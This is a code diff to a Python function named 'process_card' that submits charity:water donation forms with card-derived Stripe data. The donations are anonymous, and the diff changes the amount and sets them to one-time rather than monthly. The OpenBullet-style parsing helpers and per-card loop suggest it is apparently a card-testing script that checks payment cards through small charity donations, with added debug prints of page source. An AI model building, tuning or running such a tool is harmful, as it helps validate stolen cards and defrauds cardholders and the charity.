@@ -463,7 +463,8 @@ async def process_card(data, card):
         'UseCustomCipherSuites': False,
         'CustomCipherSuites': []
     })
-    
+    print(data.get('SOURCE', ''))
+    print("--------------------------------")
     data['ExecutingBlock'] = "Parse"
     csrf = parse_between_strings(data, data.get('SOURCE', ''), '<meta name="csrf-token" content="', '" />', True, "", "", False)
     data['csrf'] = csrf
@@ -549,18 +550,18 @@ async def process_card(data, card):
         'payment_intent[payment_method]': data.get('stripe_id', ''),
         'payment_intent[setup_future_usage]': 'off_session',
         'disable_existing_subscription_check': 'false',
-        'donation_form[amount]': '1',
+        'donation_form[amount]': '6',
         'donation_form[anonymous]': 'true',
         'donation_form[comment]': '',
         'donation_form[display_name]': '',
         'donation_form[email]': data.get('email', ''),
         'donation_form[name]': data.get('last', ''),
         'donation_form[payment_gateway_token]': '',
-        'donation_form[payment_monthly_subscription]': 'true',
+        'donation_form[payment_monthly_subscription]': 'false',
         'donation_form[surname]': data.get('first', ''),
         'donation_form[campaign_id]': 'a5826748-d59d-4f86-a042-1e4c030720d5',
         'donation_form[setup_intent_id]': '',
-        'donation_form[subscription_period]': 'monthly',
+        'donation_form[subscription_period]': 'once',
         'donation_form[metadata][donation_kind]': 'water',
         'donation_form[metadata][email_consent_granted]': 'false',
         'donation_form[metadata][full_donate_page_url]': 'https://www.charitywater.org/',
